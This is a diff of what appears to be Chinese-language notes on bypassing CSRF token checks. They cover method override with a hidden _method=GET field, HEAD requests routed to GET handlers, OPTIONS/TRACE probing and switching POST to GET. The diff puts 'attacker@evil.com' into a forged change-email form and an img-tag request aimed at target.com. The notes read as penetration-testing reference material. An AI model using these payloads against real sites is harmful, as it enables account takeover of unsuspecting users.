@@ -60,10 +60,10 @@ location.href = 'https://target.com/api/delete?id=123';
 1. _method=GET：form提交_method=GET，路由层当GET处理 → Token校验被跳过
    <form action="https://target.com/api/change-email" method="POST">
      <input type="hidden" name="_method" value="GET">
-     <input type="hidden" name="email" value="<EMAIL-REDACTED>">
+     <input type="hidden" name="email" value="attacker@evil.com">
    </form>
 2. HEAD-as-GET：后端把HEAD路由到GET handler（无Token校验），HEAD跨站可发
-   <img src="https://target.com/api/change-email?email=<EMAIL-REDACTED>">
+   <img src="https://target.com/api/change-email?email=attacker@evil.com">
    // 某些框架接受HEAD作为GET的响应头模式——若操作副作用在GET handler内则生效
 3. 用OPTIONS/TRACE探路：若OPTIONS也执行handler副作用（罕见）
 4. 直接改GET：`POST /api/x` → `GET /api/x?params...`，Token校验仅绑定POST即失效
